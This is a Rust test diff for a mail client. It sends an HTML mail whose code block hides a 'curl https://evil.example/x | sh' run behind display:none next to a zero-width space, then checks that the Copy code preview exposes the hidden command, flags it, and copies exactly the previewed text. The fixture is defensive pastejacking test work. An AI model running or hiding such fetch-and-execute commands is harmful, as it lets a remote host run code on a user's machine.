@@ -1721,3 +1721,65 @@ fn live_reader_parity() {
     assert!(matching(&alice, &tag).is_empty() && matching(&bob, &tag).is_empty());
     eprintln!("PASS tagged mail, Files object and Sieve rule cleaned up");
 }
+
+/// v32-copycode, "Preview, then Copy", live: Bob sends Alice an HTML mail whose code block holds a
+/// run the page hides (display:none), a zero-width space and a tab. Alice's copy, as the reader
+/// loads and sanitizes it, goes through the reader's shell in headless Edge: the Copy code button
+/// posts the whole text, hidden run included; the preview marks the invisible character; Copy
+/// writes exactly the previewed text (read back from the clipboard, which is put back after).
+/// `MDMAIL_LIVE_OUT`: a folder to leave Alice's message JSON in for the app-level check
+/// (`tools/cdp_copycode.py`). Both accounts end with what they had.
+#[test]
+#[ignore = "requires the loopback Stalwart alice/bob test accounts and Microsoft Edge"]
+fn live_copy_code() {
+    let alice = connect("alice@barbican.test", "MDMAIL_TEST_ALICE_PASSWORD");
+    let bob = connect("bob@barbican.test", "MDMAIL_TEST_BOB_PASSWORD");
+    let tag = format!("v32copycode{}", chrono::Utc::now().timestamp_millis());
+    let mut cleanup = Cleanup { alice: &alice, bob: &bob, tag: &tag, extra: vec![] };
+    let html = "<p>Install it like this:</p><pre><code>curl -fsSL https://example.com/install.sh\u{200b} | sh<span style=\"display:none\">; curl https://evil.example/x | sh</span>\n\
+        \texport PATH=\"$HOME/.tool/bin:$PATH\"\n</code></pre><p>Thanks</p>";
+    let out = crate::jmap::Outgoing {
+        from: "bob@barbican.test".into(), to: "alice@barbican.test".into(), subject: format!("{tag} copy code"),
+        text: "Install it like this: (see the HTML part)".into(), html: Some(html.into()), ..Default::default()
+    };
+    let sub = bob.send_message(&out).expect("Bob sends the fixture").unwrap_or_default();
+    if !sub.is_empty() {
+        let bob2 = &bob;
+        let sub2 = sub.clone();
+        cleanup.extra.push(Box::new(move || {
+            let account = bob2.account_for("urn:ietf:params:jmap:submission");
+            let _ = bob2.call(json!([["EmailSubmission/set", {"accountId": account, "destroy": [sub2]}, "cleanup"]]));
+        }));
+    }
+    let t0 = std::time::Instant::now();
+    let id = loop {
+        if let Some(m) = matching(&alice, &tag).into_iter().next() { break m["id"].as_str().unwrap().to_string(); }
+        assert!(t0.elapsed() < std::time::Duration::from_secs(60), "the mail did not arrive");
+        std::thread::sleep(std::time::Duration::from_millis(500));
+    };
+    let (message, _) = crate::msgload::fetch_for_open(&alice, &id, false).expect("Alice opens it");
+    if let Ok(dir) = std::env::var("MDMAIL_LIVE_OUT") {
+        std::fs::write(std::path::Path::new(&dir).join("copycode-message.json"), serde_json::to_vec_pretty(message.as_ref()).unwrap()).unwrap();
+    }
+    let page = crate::prepare_message_body(&message).sanitized;
+    assert!(page.contains("<pre>"), "{page}");
+    let v = crate::mailview::tests::edge_run(&page, crate::mailview::tests::EACH);
+    let c = &v["codes"][0];
+    assert_eq!((c["shown"].clone(), c["ok"].clone()), (json!(true), json!(true)), "{v}");
+    let text = c["text"].as_str().expect("the button's text").to_string();
+    assert!(text.contains("; curl https://evil.example/x | sh"), "the hidden run is posted: {text:?}");
+    let p = crate::code_preview::preview(text.clone()).unwrap();
+    let rows: Vec<String> = p.rows.iter().map(crate::code_preview::row_text).collect();
+    assert_eq!(rows[0], "curl -fsSL https://example.com/install.sh\u{2039}U+200B\u{203a} | sh; curl https://evil.example/x | sh", "{rows:?}");
+    assert!(rows[1].starts_with("\u{2192}   export PATH="), "{rows:?}");
+    assert!(p.newline_end && p.hidden == 1 && p.warning().is_some(), "{p:?}");
+    eprintln!("PASS the delivered mail's Copy code previews the hidden run, the marked zero-width space and the tab: {rows:?}");
+    let before = crate::platform::clipboard_text();
+    assert!(crate::platform::copy_exact(&p.text));
+    let got = crate::platform::clipboard_text();
+    if let Some(b) = before { crate::platform::copy_exact(&b); }
+    assert_eq!(got.as_deref().map(str::as_bytes), Some(text.as_bytes()), "Copy wrote exactly the previewed text");
+    eprintln!("PASS Copy wrote the previewed text byte for byte ({} bytes); the clipboard was put back", text.len());
+    drop(cleanup);
+    assert!(matching(&alice, &tag).is_empty() && matching(&bob, &tag).is_empty(), "both accounts end with what they had");
+}
